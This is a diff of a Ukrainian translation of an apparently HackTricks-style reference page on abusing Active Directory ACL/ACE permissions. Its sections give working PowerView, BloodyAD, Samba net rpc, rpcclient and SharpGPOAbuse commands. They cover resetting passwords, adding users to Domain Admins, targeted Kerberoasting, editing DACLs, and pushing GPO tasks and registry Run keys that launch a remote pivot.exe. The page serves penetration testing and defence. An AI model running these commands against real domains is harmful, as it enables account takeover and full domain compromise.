@@ -1,8 +1,8 @@
-# Зловживання ACL/ACE Active Directory
+# <span class="translation-source-anchor" id="abusing-active-directory-aclsaces"></span>Зловживання ACL/ACE в Active Directory
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-**Ця сторінка здебільшого містить стислий виклад методик із** [**https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-active-directory-acls-aces**](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-active-directory-acls-aces) **та** [**https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges**](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges)**. Докладніше дивіться в оригінальних статтях.**<sup>[[1]](#references)[[2]](#references)[[3]](#references)</sup>
+**Ця сторінка здебільшого містить огляд методів із** [**https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-active-directory-acls-aces**](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/abusing-active-directory-acls-aces) **та** [**https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges**](https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/privileged-accounts-and-token-privileges)**. Щоб дізнатися більше, перегляньте оригінальні статті.**<sup>[[1]](#references)[[2]](#references)[[3]](#references)</sup>
 
 ## BadSuccessor
 
@@ -11,27 +11,27 @@
 BadSuccessor.md
 {{#endref}}
 
-Про зловживання ACL видалених об’єктів і відновлення облікових записів див. [відновлення об’єктів із кошика AD](../privileged-groups-and-token-privileges.md#reanimating-a-deleted-account-through-delegated-acls).
+Про зловживання ACL для видалених об’єктів і відновлення облікових записів див. [Відновлення об’єктів із кошика Active Directory](../privileged-groups-and-token-privileges.md#reanimating-a-deleted-account-through-delegated-acls).
 
-## **Права GenericAll для користувача**
+## <span class="translation-source-anchor" id="genericall-rights-on-user"></span>**Права GenericAll для користувача**
 
 Цей привілей надає зловмиснику повний контроль над цільовим обліковим записом користувача. Після підтвердження прав `GenericAll` за допомогою команди `Get-ObjectAcl` зловмисник може:
 
-- **Змінити пароль цілі**: за допомогою `net user <username> <password> /domain` зловмисник може скинути пароль користувача.
-- У Linux це можна зробити так само через SAMR за допомогою Samba `net rpc`:<sup>[[9]](#references)[[10]](#references)</sup>
+- **Змінити пароль цільового користувача**: за допомогою `net user <username> <password> /domain` зловмисник може скинути пароль користувача.
+- У Linux це також можна зробити через SAMR за допомогою Samba `net rpc`:<sup>[[9]](#references)[[10]](#references)</sup>
 
 ```bash
 # Reset target user's password over SAMR from Linux
 net rpc password <samAccountName> '<NewPass>' -U <domain>/<user>%'<pass>' -S <dc_fqdn>
 ```
 
-- **Якщо обліковий запис вимкнено, очистіть прапорець UAC**: `GenericAll` дозволяє редагувати `userAccountControl`. У Linux BloodyAD може прибрати прапорець `ACCOUNTDISABLE`:<sup>[[8]](#references)[[10]](#references)</sup>
+- **Якщо обліковий запис вимкнено, очистити прапорець UAC**: `GenericAll` дає змогу редагувати `userAccountControl`. У Linux BloodyAD може зняти прапорець `ACCOUNTDISABLE`:<sup>[[8]](#references)[[10]](#references)</sup>
 
 ```bash
 bloodyAD --host <dc_fqdn> -d <domain> -u <user> -p '<pass>' remove uac <samAccountName> -f ACCOUNTDISABLE
 ```
 
-- **Targeted Kerberoasting**: Призначте SPN обліковому запису користувача, щоб зробити його вразливим до Kerberoasting, а потім скористайтеся Rubeus і targetedKerberoast.py, щоб отримати хеші ticket-granting ticket (TGT) і спробувати їх зламати.
+- **Цільовий Kerberoasting**: призначте обліковому запису користувача SPN, щоб зробити його вразливим до Kerberoasting, а потім скористайтеся Rubeus і targetedKerberoast.py, щоб отримати хеші квитка видачі квитків (TGT) і спробувати їх зламати.
 
 ```bash
 Set-DomainObject -Credential $creds -Identity <username> -Set @{serviceprincipalname="fake/NOTHING"}
@@ -39,23 +39,23 @@ Set-DomainObject -Credential $creds -Identity <username> -Set @{serviceprincipal
 Set-DomainObject -Credential $creds -Identity <username> -Clear serviceprincipalname -Verbose
 ```
 
-- **Targeted ASREPRoasting**: Вимкніть попередню автентифікацію для користувача, зробивши його обліковий запис вразливим до ASREPRoasting.
+- **Цільовий ASREPRoasting**: вимкніть попередню автентифікацію для користувача, зробивши його обліковий запис уразливим до ASREPRoasting.
 
 ```bash
 Set-DomainObject -Identity <username> -XOR @{UserAccountControl=4194304}
 ```
 
-- **Shadow Credentials / Key Credential Link**: Маючи `GenericAll` для користувача, можна додати облікові дані на основі сертифіката й автентифікуватися від його імені, не змінюючи його пароль. Див.:
+- **Тіньові облікові дані / посилання на ключові облікові дані**: маючи `GenericAll` для користувача, можна додати облікові дані на основі сертифіката й автентифікуватися від його імені, не змінюючи пароль. Див.:
 
 {{#ref}}
 shadow-credentials.md
 {{#endref}}
 
-## **Права GenericAll на групу**
+## <span class="translation-source-anchor" id="genericall-rights-on-group"></span>**Права GenericAll для групи**
 
-Цей привілей дає зловмиснику змогу змінювати членство в групі, якщо він має права `GenericAll` для такої групи, як `Domain Admins`. Визначивши розрізнюване ім’я групи за допомогою `Get-NetGroup`, зловмисник може:
+Цей привілей дає зловмиснику змогу змінювати членство в групах, якщо він має права `GenericAll` для такої групи, як `Domain Admins`. Визначивши розрізнене ім’я групи за допомогою `Get-NetGroup`, зловмисник може:
 
-- **Додати себе до групи Domain Admins**: це можна зробити за допомогою прямих команд або модулів на кшталт Active Directory чи PowerSploit.
+- **Додати себе до групи Domain Admins**: це можна зробити безпосередніми командами або за допомогою таких модулів, як Active Directory чи PowerSploit.
 
 ```bash
 net group "domain admins" spotless /add /domain
@@ -63,7 +63,7 @@ Add-ADGroupMember -Identity "domain admins" -Members spotless
 Add-NetGroupUser -UserName spotless -GroupName "domain admins" -Domain "offense.local"
 ```
 
-- З Linux ви також можете скористатися BloodyAD, щоб додати себе до довільних груп, якщо маєте права GenericAll/Write на їхнє членство. Якщо цільова група вкладена в «Remote Management Users», ви одразу отримаєте доступ через WinRM до хостів, які враховують цю групу:<sup>[[8]](#references)</sup>
+- У Linux також можна скористатися BloodyAD, щоб додати себе до довільних груп, якщо маєте права GenericAll/Write на членство в них. Якщо цільова група вкладена в «Remote Management Users», ви одразу отримаєте доступ до WinRM на хостах, які використовують цю групу:<sup>[[8]](#references)</sup>
 
 ```bash
 # Linux tooling example (BloodyAD) to add yourself to a target group
@@ -73,42 +73,42 @@ bloodyAD --host <dc-fqdn> -d <domain> -u <user> -p '<pass>' add groupMember "<Ta
 netexec winrm <dc-fqdn> -u <user> -p '<pass>'
 ```
 
-## **GenericAll / GenericWrite / Write on Computer/User**
+## <span class="translation-source-anchor" id="genericall--genericwrite--write-on-computeruser"></span>**GenericAll / GenericWrite / Write для комп’ютера/користувача**
 
-Наявність цих привілеїв на об’єкті комп’ютера або обліковому записі користувача дає змогу:
+Наявність цих привілеїв для об’єкта комп’ютера або облікового запису користувача дає змогу:
 
-- **Kerberos Resource-based Constrained Delegation**: Дає змогу захопити об’єкт комп’ютера.
-- **Shadow Credentials**: Використати цю техніку, щоб видати себе за обліковий запис комп’ютера або користувача, скориставшись привілеями для створення shadow credentials.
+- **Обмежене делегування на основі ресурсів Kerberos**: дає змогу захопити контроль над об’єктом комп’ютера.
+- **Тіньові облікові дані**: використайте цю техніку, щоб видати себе за комп’ютер або користувача, зловживаючи привілеями для створення тіньових облікових даних.
 
-## Переміщення об’єкта до OU з успадкованими дозволами
+## <span class="translation-source-anchor" id="moving-an-object-into-inherited-ou-permissions"></span>Переміщення об’єкта в OU із успадкованими дозволами
 
-Шлях атаки може поєднувати **права на переміщення облікового запису** з **правами на запис, успадкованими від цільового OU**, навіть якщо жоден із принципалів спочатку не може змінювати чутливі атрибути облікового запису. Перевірте дозволи на переміщення вихідного об’єкта та `CreateChild` у цільовому OU, перемістіть об’єкт, а потім повторно перевірте його ефективний DACL. Наприклад, `Set-DomainObjectDN -Identity <user> -DestinationDN 'OU=<destination>,DC=<domain>,DC=<tld>'` у powerview.py переміщує користувача; після цього контрольована група з успадкованим `GenericWrite` на цьому OU може додати [shadow credential](shadow-credentials.md). Саме переміщення не створює успадкованого права.<sup>[[18]](#references)</sup>
+Шлях атаки може поєднувати **права на переміщення облікового запису** з **правами на запис, успадкованими від цільового OU**, навіть якщо спочатку жоден із принципалів не може змінювати конфіденційні атрибути облікового запису. Перевірте дозволи на переміщення вихідного об’єкта та `CreateChild` у місці призначення, перемістіть об’єкт, а потім повторно перевірте його ефективний DACL. Наприклад, `Set-DomainObjectDN -Identity <user> -DestinationDN 'OU=<destination>,DC=<domain>,DC=<tld>'` у powerview.py переміщує користувача; після цього контрольована група з успадкованим `GenericWrite` для цього OU може додати [тіньові облікові дані](shadow-credentials.md). Саме переміщення не створює успадкованих прав.<sup>[[18]](#references)</sup>
 
-Якщо у вас є `GenericAll` на OU, але немає відповідного успадкованого ACE, команда `bloodyAD --host <dc> -d <domain> -k add genericAll 'OU=<destination>,DC=<domain>,DC=<tld>' <controlled-user>` може додати його для дочірніх об’єктів. Перевірте цільовий обліковий запис окремо: **для облікових записів, захищених AdminSDHolder, успадкування вимкнено**, тому ACE на OU може впливати на звичайних користувачів, але не діяти на захищеного користувача. Див. [AdminSDHolder and SDProp](../privileged-groups-and-token-privileges.md#adminsdholder-group).<sup>[[18]](#references)</sup>
+Якщо у вас є `GenericAll` для OU, але немає відповідного успадкованого ACE, `bloodyAD --host <dc> -d <domain> -k add genericAll 'OU=<destination>,DC=<domain>,DC=<tld>' <controlled-user>` може додати такий ACE для дочірніх об’єктів. Окремо перевірте цільовий обліковий запис: **для облікових записів, захищених AdminSDHolder, успадкування вимкнено**, тому ACE для OU може впливати на звичайних користувачів, але не спрацьовувати для захищеного користувача. Див. [AdminSDHolder і SDProp](../privileged-groups-and-token-privileges.md#adminsdholder-group).<sup>[[18]](#references)</sup>
 
-Окремий шлях зловживання можливий, коли привілейований скрипт періодичного очищення вибирає OU на основі ACE, на які може впливати зловмисник, а потім виконує для їхніх дочірніх об’єктів `Set-ADObject -Clear adminCount` **і** `$acl.SetAccessRuleProtection($False, $False)`. Якщо ви можете змінити DACL OU, надайте групі, яку перевіряє скрипт, потрібний ACE `ExtendedRight` або `GenericAll`; окремо перевірте, чи можете запустити завдання. Тоді привілейоване завдання може відновити успадкування для раніше захищеного облікового запису, дозволивши застосувати ACE OU. Перевірте точний скрипт, дозвіл на запуск і результівний DACL; саме лише очищення `adminCount` не вмикає успадкування, а SDProp може знову захистити облікові записи, які залишаються в захищених групах.<sup>[[18]](#references)</sup>
+Існує окремий шлях зловживання: привілейований сценарій планового очищення вибирає OU на основі ACE, на які може впливати зловмисник, а потім виконує для їхніх дочірніх об’єктів `Set-ADObject -Clear adminCount` **і** `$acl.SetAccessRuleProtection($False, $False)`. Якщо ви можете змінювати DACL OU, надайте групі, яку перевіряє сценарій, необхідний ACE з правом `ExtendedRight` або `GenericAll`; окремо перевірте, чи можете ви запустити завдання. Після цього привілейоване завдання може відновити успадкування для раніше захищеного облікового запису, що дасть змогу застосувати ACE для OU. Перевірте точний сценарій, дозвіл на запуск і результівний DACL; саме лише очищення `adminCount` не вмикає успадкування, а SDProp може знову захистити облікові записи, які залишаються в захищених групах.<sup>[[18]](#references)</sup>
 
-## **WriteProperty on Group**
+## <span class="translation-source-anchor" id="writeproperty-on-group"></span>**WriteProperty для групи**
 
-Якщо користувач має права `WriteProperty` на всі об’єкти певної групи (наприклад, `Domain Admins`), він може:
+Якщо користувач має права `WriteProperty` для всіх об’єктів певної групи (наприклад, `Domain Admins`), він може:
 
-- **Додати себе до групи Domain Admins**: Цього можна досягти, поєднавши команди `net user` і `Add-NetGroupUser`; цей спосіб дає змогу підвищити привілеї в домені.
-
-```bash
-net user spotless /domain; Add-NetGroupUser -UserName spotless -GroupName "domain admins" -Domain "offense.local"; net user spotless /domain
-```
-
-## **Self (Самостійне членство) у групі**
-
-Цей привілей дає зловмисникам змогу додавати себе до певних груп, наприклад `Domain Admins`, за допомогою команд, що безпосередньо змінюють членство в групах. Щоб додати себе до групи, виконайте таку послідовність команд:
+- **Додати себе до групи Domain Admins**: цього можна досягти, поєднавши команди `net user` і `Add-NetGroupUser`; цей метод дає змогу підвищити привілеї в домені.
 
 ```bash
 net user spotless /domain; Add-NetGroupUser -UserName spotless -GroupName "domain admins" -Domain "offense.local"; net user spotless /domain
 ```
 
-## **WriteProperty (Self-Membership)**
+## <span class="translation-source-anchor" id="self-self-membership-on-group"></span>**Self (членство самого себе) для групи**
 
-Подібна привілея дає змогу зловмисникам безпосередньо додавати себе до груп, змінюючи властивості груп, якщо вони мають право `WriteProperty` для цих груп. Перевірка та використання цієї привілеї виконуються за допомогою:
+Цей привілей дає змогу зловмисникам додавати себе до певних груп, зокрема `Domain Admins`, за допомогою команд, що безпосередньо змінюють членство в групі. Наведена нижче послідовність команд дає змогу додати себе до групи:
+
+```bash
+net user spotless /domain; Add-NetGroupUser -UserName spotless -GroupName "domain admins" -Domain "offense.local"; net user spotless /domain
+```
+
+## <span class="translation-source-anchor" id="writeproperty-self-membership"></span>**WriteProperty (членство самого себе)**
+
+Подібний привілей дає змогу зловмисникам безпосередньо додавати себе до груп, змінюючи властивості групи, якщо вони мають право `WriteProperty` для цих груп. Перевірити й використати цей привілей можна за допомогою:
 
 ```bash
 Get-ObjectAcl -ResolveGUIDs | ? {$_.objectdn -eq "CN=Domain Admins,CN=Users,DC=offense,DC=local" -and $_.IdentityReference -eq "OFFENSE\spotless"}
@@ -117,7 +117,7 @@ net group "domain admins" spotless /add /domain
 
 ## **ForceChangePassword**
 
-Наявність права `ExtendedRight` для користувача `User-Force-Change-Password` дає змогу скидати пароль, не знаючи поточного пароля. Перевірити це право та скористатися ним можна через PowerShell або альтернативні інструменти командного рядка. Є кілька способів скинути пароль користувача, зокрема через інтерактивні сеанси та однорядкові команди для неінтерактивних середовищ. Команди варіюються від простих викликів PowerShell до використання `rpcclient` у Linux, демонструючи різноманітність векторів атак.
+Наявність права `ExtendedRight` для користувача щодо `User-Force-Change-Password` дає змогу скинути пароль, не знаючи поточного. Перевірити це право та скористатися ним можна через PowerShell або інші інструменти командного рядка; доступно кілька способів скинути пароль користувача, зокрема в інтерактивному сеансі або за допомогою однорядкової команди в неінтерактивному середовищі. Команди варіюються від простих викликів PowerShell до використання `rpcclient` у Linux, що демонструє різноманітність векторів атаки.
 
 ```bash
 Get-ObjectAcl -SamAccountName delegate -ResolveGUIDs | ? {$_.IdentityReference -eq "OFFENSE\spotless"}
@@ -130,9 +130,9 @@ rpcclient -U KnownUsername 10.10.10.192
 > setuserinfo2 UsernameChange 23 'ComplexP4ssw0rd!'
 ```
 
-## **WriteOwner над групою**
+## <span class="translation-source-anchor" id="writeowner-on-group"></span>**WriteOwner для групи**
 
-Якщо зловмисник виявить, що має права `WriteOwner` щодо групи, він може змінити власника групи на себе. Це особливо небезпечно, якщо йдеться про групу `Domain Admins`, оскільки зміна власника надає ширший контроль над атрибутами групи та її членством. Процес передбачає визначення потрібного об’єкта за допомогою `Get-ObjectAcl`, а потім зміну власника за допомогою `Set-DomainObjectOwner` — за SID або ім’ям.
+Якщо зловмисник виявить, що має право `WriteOwner` щодо групи, він може змінити власника групи на себе. Це особливо небезпечно, якщо йдеться про групу `Domain Admins`, оскільки зміна власника дає ширший контроль над атрибутами групи та її членством. Процес передбачає визначення потрібного об’єкта за допомогою `Get-ObjectAcl`, а потім використання `Set-DomainObjectOwner`, щоб змінити власника, указавши SID або ім’я.
 
 ```bash
 Get-ObjectAcl -ResolveGUIDs | ? {$_.objectdn -eq "CN=Domain Admins,CN=Users,DC=offense,DC=local" -and $_.IdentityReference -eq "OFFENSE\spotless"}
@@ -140,19 +140,19 @@ Set-DomainObjectOwner -Identity S-1-5-21-2552734371-813931464-1050690807-512 -Ow
 Set-DomainObjectOwner -Identity Herman -OwnerIdentity nico
 ```
 
-## **GenericWrite для користувача**
+## <span class="translation-source-anchor" id="genericwrite-on-user"></span>**GenericWrite для користувача**
 
-Цей дозвіл дає зловмиснику змогу змінювати властивості користувача. Зокрема, маючи доступ `GenericWrite`, зловмисник може змінити шлях до сценарію входу користувача, щоб виконати шкідливий сценарій під час входу користувача в систему. Для цього команда `Set-ADObject` оновлює властивість `scriptpath` цільового користувача, вказуючи на сценарій зловмисника.
+Цей дозвіл дає зловмиснику змогу змінювати властивості користувача. Зокрема, маючи доступ `GenericWrite`, зловмисник може змінити шлях до сценарію входу користувача, щоб під час входу користувача запустився шкідливий сценарій. Для цього за допомогою команди `Set-ADObject` властивість `scriptpath` цільового користувача змінюють так, щоб вона вказувала на сценарій зловмисника.
 
 ```bash
 Set-ADObject -SamAccountName delegate -PropertyName scriptpath -PropertyValue "\\10.0.0.5\totallyLegitScript.ps1"
 ```
 
-Вужчого ACE `WriteProperty`, обмеженого атрибутом [`scriptPath`](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-ada3/c640630e-23ff-44e7-886f-16df9574039e) користувача, може бути достатньо; `GenericWrite` не потрібен. Поєднайте це право на атрибут із доступним для запису скриптом у дереві `SYSVOL\<domain>\scripts` або `NETLOGON` домену, а потім оцініть, чи ймовірно, що цільовий користувач увійде в систему та запустить скрипт. Під час входу скрипт виконується в контексті цього користувача. Перевіряйте ефективні ACL AD і файлових ресурсів окремо; відповідний ACE Allow або сама лише доступна для запису директорія не підтверджують, що весь ланцюжок працюватиме.
+Може бути достатньо вужчого права ACE `WriteProperty`, обмеженого атрибутом [`scriptPath` користувача](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-ada3/c640630e-23ff-44e7-886f-16df9574039e); право `GenericWrite` не потрібне. Поєднайте це право на атрибут із доступним для запису сценарієм у дереві `SYSVOL\<domain>\scripts` домену або `NETLOGON`, а потім оцініть, чи ймовірно, що цільовий користувач увійде в систему й запустить сценарій. Сценарій запускається під обліковим записом цього користувача під час входу. Окремо перевірте ефективні ACL Active Directory та файлів/спільних ресурсів: наявність відповідного ACE Allow або доступного для запису каталогу сама по собі не підтверджує повний ланцюжок.
 
-## **GenericWrite on Group**
+## <span class="translation-source-anchor" id="genericwrite-on-group"></span>**GenericWrite для групи**
 
-З цим привілеєм зловмисники можуть маніпулювати членством у групах, наприклад додавати до певних груп себе або інших користувачів. Для цього створюють об’єкт облікових даних, використовують його, щоб додавати користувачів до групи або видаляти їх, а потім перевіряють зміни членства за допомогою команд PowerShell.
+Маючи це право, зловмисники можуть змінювати склад груп, наприклад додавати до певних груп себе або інших користувачів. Для цього створюють об’єкт облікових даних, використовують його для додавання користувачів до групи або вилучення їх із неї, а потім перевіряють зміни членства за допомогою команд PowerShell.
 
 ```bash
 $pwd = ConvertTo-SecureString 'JustAWeirdPwd!$' -AsPlainText -Force
@@ -162,7 +162,7 @@ Get-DomainGroupMember -Identity "Group Name" | Select MemberName
 Remove-DomainGroupMember -Credential $creds -Identity "Group Name" -Members 'username' -Verbose
 ```
 
-- З Linux Samba `net` може додавати/видаляти учасників, якщо у вас є `GenericWrite` для групи (корисно, коли PowerShell/RSAT недоступні):<sup>[[9]](#references)[[10]](#references)</sup>
+- У Linux за допомогою Samba `net` можна додавати учасників до групи або вилучати їх, якщо ви маєте право `GenericWrite` для цієї групи (корисно, коли PowerShell/RSAT недоступні):<sup>[[9]](#references)[[10]](#references)</sup>
 
 ```bash
 # Add yourself to the target group via SAMR
@@ -173,7 +173,7 @@ net rpc group members "<Group Name>" -U <domain>/<user>%'<pass>' -S <dc_fqdn>
 
 ## **WriteDACL + WriteOwner**
 
-Володіння об’єктом AD і наявність привілеїв `WriteDACL` для нього дають зловмиснику змогу надати собі привілеї `GenericAll` щодо цього об’єкта. Це виконується за допомогою маніпуляцій з ADSI, що дає повний контроль над об’єктом і змогу змінювати його членство в групах. Попри це, під час спроби скористатися цими привілеями за допомогою командлетів `Set-Acl` / `Get-Acl` модуля Active Directory існують обмеження.<sup>[[4]](#references)[[7]](#references)</sup>
+Володіння об’єктом AD і наявність для нього права `WriteDACL` дають зловмиснику змогу надати собі право `GenericAll` для цього об’єкта. Це робиться за допомогою маніпуляцій з ADSI, що дає змогу повністю контролювати об’єкт і змінювати його членство в групах. Однак спроби використати ці права за допомогою командлетів модуля Active Directory `Set-Acl` / `Get-Acl` мають обмеження.<sup>[[4]](#references)[[7]](#references)</sup>
 
 ```bash
 $ADSI = [ADSI]"LDAP://CN=test,CN=Users,DC=offense,DC=local"
@@ -183,9 +183,9 @@ $ADSI.psbase.ObjectSecurity.SetAccessRule($ACE)
 $ADSI.psbase.commitchanges()
 ```
 
-### Швидке захоплення через WriteDACL/WriteOwner (PowerView)
+### <span class="translation-source-anchor" id="writedaclwriteowner-quick-takeover-powerview"></span>Швидке захоплення контролю через WriteDACL/WriteOwner (PowerView)
 
-Якщо у вас є `WriteOwner` і `WriteDacl` для облікового запису користувача або служби, ви можете отримати повний контроль і скинути його пароль за допомогою PowerView, не знаючи старого пароля:
+Якщо ви маєте права `WriteOwner` і `WriteDacl` для облікового запису користувача або служби, за допомогою PowerView можна отримати повний контроль і скинути його пароль, не знаючи старого:
 
 ```powershell
 # Load PowerView
@@ -199,91 +199,91 @@ $cred = ConvertTo-SecureString 'P@ssw0rd!2025#' -AsPlainText -Force
 Set-DomainUserPassword -Identity <TargetUser> -AccountPassword $cred -Verbose
 ```
 
-Примітки:
-- Можливо, спершу потрібно буде змінити власника на себе, якщо у вас є лише `WriteOwner`:
+Notes:
+- Якщо у вас є лише право `WriteOwner`, спершу може знадобитися змінити власника на себе:
 
 ```powershell
 Set-DomainObjectOwner -Identity <TargetUser> -OwnerIdentity <You>
 ```
 
-- Перевірте доступ через будь-який протокол (SMB/LDAP/RDP/WinRM) після скидання пароля.
+- Після скидання пароля перевірте доступ за допомогою будь-якого протоколу (SMB/LDAP/RDP/WinRM).
 
-## **Реплікація в домені (DCSync)**
+## <span class="translation-source-anchor" id="replication-on-the-domain-dcsync"></span>**Реплікація домену (DCSync)**
 
-Атака DCSync використовує певні дозволи на реплікацію в домені, щоб імітувати контролер домену та синхронізувати дані, зокрема облікові дані користувачів. Ця потужна техніка потребує таких дозволів, як `DS-Replication-Get-Changes`, що дає змогу зловмисникам витягувати конфіденційну інформацію із середовища AD без безпосереднього доступу до контролера домену.<sup>[[5]](#references)</sup> [**Дізнайтеся більше про атаку DCSync тут.**](../dcsync.md)
+Атака DCSync використовує певні дозволи на реплікацію в домені, щоб імітувати контролер домену й синхронізувати дані, зокрема облікові дані користувачів. Для цієї потужної техніки потрібні такі дозволи, як `DS-Replication-Get-Changes`, що дає зловмисникам змогу отримувати конфіденційну інформацію із середовища AD без прямого доступу до контролера домену.<sup>[[5]](#references)</sup> [**Докладніше про атаку DCSync.**](../dcsync.md)
 
 ## Делегування GPO <a href="#gpo-delegation" id="gpo-delegation"></a>
 
-### Делегування GPO
+### <span class="translation-source-anchor" id="gpo-delegation-1"></span>Делегування GPO
 
-Делегований доступ до керування об’єктами групової політики (GPO) може створювати значні ризики для безпеки. Наприклад, якщо користувачеві на кшталт `offense\spotless` делеговано права керування GPO, він може мати такі привілеї, як **WriteProperty**, **WriteDacl** і **WriteOwner**. Цими дозволами можна зловживати зі шкідливою метою; це можна виявити за допомогою PowerView: `bash Get-ObjectAcl -ResolveGUIDs | ? {$_.IdentityReference -eq "OFFENSE\spotless"}`<sup>[[6]](#references)</sup>
+Делегований доступ для керування об’єктами групової політики (GPO) може становити значний ризик для безпеки. Наприклад, якщо користувачеві, як-от `offense\spotless`, делеговано права на керування GPO, він може мати такі привілеї, як **WriteProperty**, **WriteDacl** і **WriteOwner**. Цими дозволами можна зловживати зі зловмисною метою, що виявляється за допомогою PowerView: `bash Get-ObjectAcl -ResolveGUIDs | ? {$_.IdentityReference -eq "OFFENSE\spotless"}`<sup>[[6]](#references)</sup>
 
-### Перелік дозволів GPO
+### <span class="translation-source-anchor" id="enumerate-gpo-permissions"></span>Перелік дозволів GPO
 
-Щоб виявити неправильно налаштовані GPO, можна об’єднати командлети PowerSploit. Це дає змогу знайти GPO, якими має право керувати певний користувач: `powershell Get-NetGPO | %{Get-ObjectAcl -ResolveGUIDs -Name $_.Name} | ? {$_.IdentityReference -eq "OFFENSE\spotless"}`
+Щоб виявити неправильно налаштовані GPO, можна послідовно запускати командлети PowerSploit. Це дає змогу знаходити GPO, якими певний користувач має право керувати: `powershell Get-NetGPO | %{Get-ObjectAcl -ResolveGUIDs -Name $_.Name} | ? {$_.IdentityReference -eq "OFFENSE\spotless"}`
 
-**Комп’ютери, до яких застосовано певну політику**: можна визначити, до яких комп’ютерів застосовується певний GPO, щоб зрозуміти потенційний масштаб впливу. `powershell Get-NetOU -GUID "{DDC640FF-634A-4442-BC2E-C05EED132F0C}" | % {Get-NetComputer -ADSpath $_}`
+**Комп’ютери, до яких застосовано певну політику**: можна визначити, до яких комп’ютерів застосовується конкретна GPO, що допомагає оцінити потенційний масштаб впливу. `powershell Get-NetOU -GUID "{DDC640FF-634A-4442-BC2E-C05EED132F0C}" | % {Get-NetComputer -ADSpath $_}`
 
-**Політики, застосовані до певного комп’ютера**: щоб побачити, які політики застосовано до конкретного комп’ютера, можна скористатися командами на кшталт `Get-DomainGPO`.
+**Політики, застосовані до певного комп’ютера**: щоб дізнатися, які політики застосовано до конкретного комп’ютера, можна використовувати такі команди, як `Get-DomainGPO`.
 
-**OU, до яких застосовано певну політику**: визначити організаційні підрозділи (OU), на які поширюється певна політика, можна за допомогою `Get-DomainOU`.
+**Підрозділи OU, до яких застосовано певну політику**: визначити організаційні підрозділи (OU), на які впливає певна політика, можна за допомогою `Get-DomainOU`.
 
-Також для переліку GPO та пошуку проблем у них можна скористатися інструментом [**GPOHound**](https://github.com/cogiceo/GPOHound).
+Для переліку GPO та пошуку проблем у них також можна скористатися інструментом [**GPOHound**](https://github.com/cogiceo/GPOHound).
 
-### Зловживання GPO — New-GPOImmediateTask
+### <span class="translation-source-anchor" id="abuse-gpo---new-gpoimmediatetask"></span>Зловживання GPO — New-GPOImmediateTask
 
-Неправильно налаштованими GPO можна скористатися для виконання коду, наприклад, створивши негайне заплановане завдання. Це можна зробити, щоб додати користувача до локальної групи адміністраторів на вразливих комп’ютерах і значно підвищити привілеї:
+Неправильно налаштовані GPO можна використати для виконання коду, наприклад, створивши негайне заплановане завдання. Це можна зробити, щоб додати користувача до локальної групи адміністраторів на вразливих комп’ютерах і значно підвищити його привілеї:
 
 ```bash
 New-GPOImmediateTask -TaskName evilTask -Command cmd -CommandArguments "/c net localgroup administrators spotless /add" -GPODisplayName "Misconfigured Policy" -Verbose -Force
 ```
 
-### Модуль GroupPolicy — зловживання GPO
+### <span class="translation-source-anchor" id="grouppolicy-module---abuse-gpo"></span>Модуль GroupPolicy — зловживання GPO
 
-Модуль GroupPolicy, якщо його встановлено, дає змогу створювати й прив’язувати нові GPO, а також задавати параметри, наприклад значення реєстру для запуску бекдорів на вразливих комп’ютерах. Для цього методу потрібно оновити GPO, а користувач має ввійти на комп’ютер, щоб відбулося виконання:
+За наявності встановленого модуля GroupPolicy можна створювати й пов’язувати нові GPO, а також задавати параметри, наприклад значення реєстру, щоб запускати бекдори на вразливих комп’ютерах. Для цього потрібно оновити GPO, а користувач має ввійти на комп’ютер, щоб виконання відбулося:
 
 ```bash
 New-GPO -Name "Evil GPO" | New-GPLink -Target "OU=Workstations,DC=dev,DC=domain,DC=io"
 Set-GPPrefRegistryValue -Name "Evil GPO" -Context Computer -Action Create -Key "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" -ValueName "Updater" -Value "%COMSPEC% /b /c start /b /min \\dc-2\software\pivot.exe" -Type ExpandString
 ```
 
-### SharpGPOAbuse - Зловживання GPO
+### <span class="translation-source-anchor" id="sharpgpoabuse---abuse-gpo"></span>SharpGPOAbuse — зловживання GPO
 
-SharpGPOAbuse дає змогу зловживати наявними GPO, додаючи завдання або змінюючи параметри без створення нових GPO. Для цього інструменту потрібно змінити наявні GPO або скористатися інструментами RSAT, щоб створити нові, перш ніж застосовувати зміни:
+SharpGPOAbuse дає змогу зловживати наявними GPO, додаючи завдання або змінюючи параметри без створення нових GPO. Цей інструмент потребує змінення наявних GPO або створення нових за допомогою засобів RSAT перед застосуванням змін:
 
 ```bash
 .\SharpGPOAbuse.exe --AddComputerTask --TaskName "Install Updates" --Author NT AUTHORITY\SYSTEM --Command "cmd.exe" --Arguments "/c \\dc-2\software\pivot.exe" --GPOName "PowerShell Logging"
 ```
 
-### Примусове оновлення політики
+### <span class="translation-source-anchor" id="force-policy-update"></span>Примусове оновлення політики
 
-Оновлення GPO зазвичай відбуваються приблизно кожні 90 хвилин. Щоб пришвидшити цей процес, особливо після внесення змін, на цільовому комп’ютері можна виконати команду `gpupdate /force`, щоб примусово запустити негайне оновлення політики. Ця команда гарантує, що всі зміни в GPO буде застосовано, не чекаючи наступного автоматичного циклу оновлення.
+Зазвичай GPO оновлюються приблизно кожні 90 хвилин. Щоб пришвидшити цей процес, особливо після внесення змін, на цільовому комп’ютері можна виконати команду `gpupdate /force`, щоб примусово оновити політику негайно. Ця команда гарантує, що всі зміни GPO буде застосовано, не чекаючи наступного циклу автоматичного оновлення.
 
-### Під капотом
+### <span class="translation-source-anchor" id="under-the-hood"></span>Що відбувається «під капотом»
 
-Перевіривши Scheduled Tasks певної GPO, наприклад `Misconfigured Policy`, можна підтвердити наявність доданих завдань, як-от `evilTask`. Такі завдання створюються за допомогою скриптів або інструментів командного рядка, призначених для зміни поведінки системи або підвищення привілеїв.
